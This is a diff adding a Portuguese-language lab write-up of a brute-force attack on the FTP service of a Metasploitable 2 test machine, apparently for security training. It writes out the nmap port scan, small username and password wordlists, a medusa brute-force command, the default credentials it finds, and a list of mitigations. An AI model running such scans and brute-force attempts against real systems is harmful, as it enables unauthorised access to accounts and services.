@@ -1,0 +1,78 @@
+# 🔐 Cenário: Ataque de força bruta em FTP (Metasploitable 2)
+
+# 1. Identificação do IP do alvo (Metasploitable)
+Comando executado no Metasploitable:
+ip a
+
+Resultado:
+IP identificado: 192.168.56.101
+
+--------------------------------------------------
+
+# 2. Varredura de portas (Kali Linux)
+Comando:
+nmap -e eth0 -sT -Pn -vv 192.168.56.101
+
+Explicação:
+-e eth0 → interface de rede
+-sT → TCP Connect Scan
+-Pn → ignora ping (host pode estar bloqueando ICMP)
+-vv → modo verboso (mais detalhes)
+
+Resultado:
+Porta 21/tcp aberta → serviço FTP ativo
+
+--------------------------------------------------
+
+# 3. Tentativa manual de acesso FTP
+Comando:
+ftp 192.168.56.101
+
+Resultado:
+Falha na autenticação (credenciais desconhecidas)
+
+--------------------------------------------------
+
+# 4. Criação de wordlists (Kali Linux)
+
+Usuários:
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+
+Senhas:
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+--------------------------------------------------
+
+# 5. Ataque de força bruta com Medusa
+
+Comando:
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
+
+Explicação:
+-h → alvo
+-U → lista de usuários
+-P → lista de senhas
+-M → módulo FTP
+-t → número de threads (velocidade do ataque)
+
+--------------------------------------------------
+
+# 6. Resultado do ataque
+
+Credenciais válidas encontradas:
+Usuário: msfadmin
+Senha: msfadmin
+
+Acesso ao serviço FTP obtido com sucesso.
+
+--------------------------------------------------
+
+# 7. Mitigação (Como corrigir a vulnerabilidade)
+
+- Implementar política de senhas fortes (mínimo 8 caracteres, com números e símbolos)
+- Configurar bloqueio após múltiplas tentativas de login (account lockout)
+- Desativar login de usuários padrão ou não utilizados
+- Desabilitar autenticação anônima no FTP
+- Utilizar autenticação multifator (MFA), quando possível
+- Monitorar logs de acesso para identificar tentativas suspeitas
+- Substituir FTP por protocolos seguros como SFTP ou FTPS
